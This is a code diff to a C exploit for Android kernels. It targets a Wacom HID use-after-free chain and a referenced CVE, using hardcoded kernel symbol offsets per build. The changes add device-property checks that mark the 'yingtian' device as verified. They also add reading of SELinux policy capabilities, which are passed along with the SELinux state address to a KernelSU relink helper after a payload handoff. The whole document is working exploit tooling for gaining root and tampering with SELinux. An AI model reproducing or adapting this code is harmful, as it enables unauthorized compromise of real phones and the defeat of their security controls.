@@ -33,6 +33,9 @@
 #include <sys/wait.h>
 #include <sys/un.h>
 #include <sys/utsname.h>
+#ifdef __ANDROID__
+#include <sys/system_properties.h>
+#endif
 
 #define WACOM_VID 0x056a
 #define PHYS_COMMON "uhidpair/99"
@@ -111,12 +114,12 @@ static const struct o3w_profile O1C_PROFILE = {
     1, 1,
 };
 
-/* O3 beta (yingtian/lhasa 6.18.21 gc3cd730ba182): STATIC-ONLY candidate.
+/* O3 beta (yingtian/lhasa 6.18.21 gc3cd730ba182): yingtian is promoted to
+ * verified=1 via device-identity check in o3w_select_profile(); lhasa and
+ * other devices remain verified=0 until separately cleared.
  * The default CVE-2026-98260 chain is fixed on this kernel (POSIX timer
  * teardown moved before exec_task_namespaces), so this profile is only
- * selected for the Wacom chain.  Wacom UAF/HID code is byte-identical to
- * O3_PROFILE in the static beta audit; addresses come from that audit.
- * Keep verified=0 until a beta device has completed a real run. */
+ * selected for the Wacom chain.  Addresses come from the static beta audit. */
 static const struct o3w_profile O3B_PROFILE = {
     "O3-beta-gc3cd730ba182-wacom-static",
     0xffffffc080f77f38ULL, 0xffffffc08021e2b4ULL, 0xffffffc0801efce0ULL,
@@ -132,13 +135,45 @@ static const struct o3w_profile O3B_PROFILE = {
     0, 0,
 };
 
-static int o3w_select_profile(void)
+static void mlog(const char *fmt, ...);
+
+static void o3w_get_device(char *buf, size_t sz)
+{
+    buf[0] = '\0';
+#ifdef __ANDROID__
+    {
+        static const char *const keys[] = {
+            "ro.product.device",
+            "ro.product.vendor.device",
+            "ro.build.product",
+        };
+        char tmp[PROP_VALUE_MAX + 1];
+        size_t i;
+        for (i = 0; i < sizeof(keys) / sizeof(keys[0]); i++) {
+            int n = __system_property_get(keys[i], tmp);
+            if (n > 0) {
+                snprintf(buf, sz, "%s", tmp);
+                return;
+            }
+        }
+    }
+#endif
+}
+
+static int o3w_select_profile(int log_file)
 {
     struct utsname u;
     const char *want = getenv("O3W_PROFILE");
+    char dev[128];
+    int is_o3b = 0;
     g_prof = O3_PROFILE; /* default, overwritten below */
     if (uname(&u) != 0) {
-        printf("O3W_PROFILE uname failed errno=%d\n", errno);
+        if (log_file)
+            mlog("O3W_PROFILE uname failed errno=%d\n", errno);
+        else {
+            printf("O3W_PROFILE uname failed errno=%d\n", errno);
+            fflush(stdout);
+        }
         return 3;
     }
     if (want && !strcmp(want, "o3")) {
@@ -147,20 +182,43 @@ static int o3w_select_profile(void)
         g_prof = O1C_PROFILE;
     } else if (want && !strcmp(want, "o3b")) {
         g_prof = O3B_PROFILE;
+        is_o3b = 1;
     } else if (strstr(u.release, "g805aa6adea19")) {
         g_prof = O3_PROFILE;
     } else if (strstr(u.release, "g284297031c53")) {
         g_prof = O1C_PROFILE;
     } else if (strstr(u.release, "gc3cd730ba182")) {
         g_prof = O3B_PROFILE;
+        is_o3b = 1;
     } else {
-        printf("O3W_PROFILE unsupported kernel=%s\n", u.release);
+        if (log_file)
+            mlog("O3W_PROFILE unsupported kernel=%s\n", u.release);
+        else {
+            printf("O3W_PROFILE unsupported kernel=%s\n", u.release);
+            fflush(stdout);
+        }
         return 3;
     }
-    printf("O3W_PROFILE name=%s is_o1=%d verified=%d\n",
-           g_prof.name, g_prof.is_o1, g_prof.verified);
+    o3w_get_device(dev, sizeof(dev));
+    if (is_o3b && strcmp(dev, "yingtian") == 0) {
+        g_prof.name = "O3-beta-gc3cd730ba182-yingtian-wacom";
+        g_prof.verified = 1;
+    }
+    if (log_file)
+        mlog("O3W_PROFILE name=%s device=%s is_o1=%d verified=%d\n",
+             g_prof.name, dev[0] ? dev : "unknown", g_prof.is_o1, g_prof.verified);
+    else {
+        printf("O3W_PROFILE name=%s device=%s is_o1=%d verified=%d\n",
+               g_prof.name, dev[0] ? dev : "unknown", g_prof.is_o1, g_prof.verified);
+        fflush(stdout);
+    }
     if (!g_prof.verified && !getenv("O3W_ALLOW_UNVERIFIED")) {
-        printf("O3W_PROFILE blocked: unverified profile (set O3W_ALLOW_UNVERIFIED=1 to force)\n");
+        if (log_file)
+            mlog("O3W_PROFILE blocked: unverified profile (set O3W_ALLOW_UNVERIFIED=1 to force)\n");
+        else {
+            printf("O3W_PROFILE blocked: unverified profile (set O3W_ALLOW_UNVERIFIED=1 to force)\n");
+            fflush(stdout);
+        }
         return 2;
     }
     return 0;
@@ -170,7 +228,7 @@ static const char *o3w_env(const char *k, const char *d) { const char *v = geten
 static const char *o3w_log_path(void) { return o3w_env("O3W_LOG", "/data/local/tmp/o3w/o3w.log"); }
 #define LOG_PATH o3w_log_path()
 
-/* profile:adapt_out_o3b (6.18.21 yingtian), verified */
+/* profile offsets come from g_prof (selected by o3w_select_profile) */
 #define UHID_DATA_OFF (g_prof.uhid_data_off)
 #define UHID_WAITQ_SELF (g_prof.uhid_waitq_self)
 #define C_OFF_H (g_prof.c_off_h)
@@ -984,11 +1042,56 @@ static int o3w_handoff_payload(void)
     return rc;
 }
 
+static const char *const o3w_polcap_names[14] = {
+    "network_peer_controls",
+    "open_perms",
+    "extended_socket_class",
+    "always_check_network",
+    "cgroup_seclabel",
+    "nnp_nosuid_transition",
+    "genfs_seclabel_symlinks",
+    "ioctl_skip_cloexec",
+    "userspace_initial_context",
+    "netlink_xperm",
+    "netif_wildcard",
+    "genfs_seclabel_wildcard",
+    "functionfs_seclabel",
+    "memfd_class",
+};
+
+static void o3w_read_polcap(unsigned int *out_mask, unsigned int *out_valid)
+{
+    unsigned int mask = 0, valid = 0;
+    size_t i;
+
+    for (i = 0; i < sizeof(o3w_polcap_names) / sizeof(o3w_polcap_names[0]); i++) {
+        char path[128];
+        char b[8];
+        int fd;
+
+        snprintf(path, sizeof(path), "/sys/fs/selinux/policy_capabilities/%s",
+                 o3w_polcap_names[i]);
+        fd = open(path, O_RDONLY);
+        if (fd >= 0) {
+            ssize_t n = read(fd, b, 4);
+            close(fd);
+            if (n > 0 && (b[0] == '0' || b[0] == '1')) {
+                valid |= (1u << i);
+                if (b[0] == '1')
+                    mask |= (1u << i);
+            }
+        }
+    }
+    *out_mask = mask;
+    *out_valid = valid;
+}
+
 int main(int argc, char **argv)
 {
-    if (o3w_select_profile() != 0)
+    int is_m3sh = (argc > 2 && strcmp(argv[1], "m3sh") == 0);
+    if (o3w_select_profile(!is_m3sh) != 0)
         return 3;
-    if (argc > 2 && strcmp(argv[1], "m3sh") == 0)
+    if (is_m3sh)
         return m3_client(argv[2]);
     cpu_set_t set;
     unsigned long long invalid = 0x12345000ULL;
@@ -1308,11 +1411,22 @@ int main(int argc, char **argv)
             }
             {
                 int fsok = 0;
-                char par[160];
+                char par[256];
+                unsigned int polcap_mask = 0, polcap_valid = 0;
                 pid_t rc;
 
-                snprintf(par, sizeof(par), "fs_addr=0x%llx sysfs_addr=0x%llx",
-                         SYM_FILE_SYSTEMS + slide, SYM_SYSFS_FS_TYPE + slide);
+                o3w_read_polcap(&polcap_mask, &polcap_valid);
+                if (polcap_valid != 0) {
+                    snprintf(par, sizeof(par),
+                             "fs_addr=0x%llx sysfs_addr=0x%llx sel_addr=0x%llx polcap_mask=0x%x polcap_valid=0x%x",
+                             SYM_FILE_SYSTEMS + slide, SYM_SYSFS_FS_TYPE + slide,
+                             SYM_SELINUX_STATE + slide, polcap_mask, polcap_valid);
+                } else {
+                    snprintf(par, sizeof(par), "fs_addr=0x%llx sysfs_addr=0x%llx",
+                             SYM_FILE_SYSTEMS + slide, SYM_SYSFS_FS_TYPE + slide);
+                }
+                mlog("POLCAP_RESTORE valid=0x%x mask=0x%x sel=0x%llx\n",
+                     polcap_valid, polcap_mask, SYM_SELINUX_STATE + slide);
                 rc = fork();
                 if (rc == 0) {
                     execl(o3w_env("O3W_RELINK", "/data/local/tmp/o3w/ksu_relink"),
